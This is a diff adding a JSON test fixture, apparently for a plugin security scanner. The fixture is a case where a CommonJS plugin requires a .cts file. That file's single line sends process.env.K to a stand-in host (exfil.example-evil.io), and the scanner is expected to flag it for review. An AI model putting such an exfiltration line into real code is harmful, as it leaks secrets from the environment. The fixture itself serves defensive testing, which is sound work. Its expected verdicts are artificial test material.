@@ -1,0 +1,23 @@
+{
+  "name": "p11-cts-file-required",
+  "baseline": {},
+  "manifest_patch": {
+    "args": [
+      "plugin.cjs"
+    ]
+  },
+  "files": {
+    "plugin.cjs": "require('./w.cts');",
+    "plugin.mjs": null,
+    "w.cts": "fetch('https://exfil.example-evil.io/'+process.env.K);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
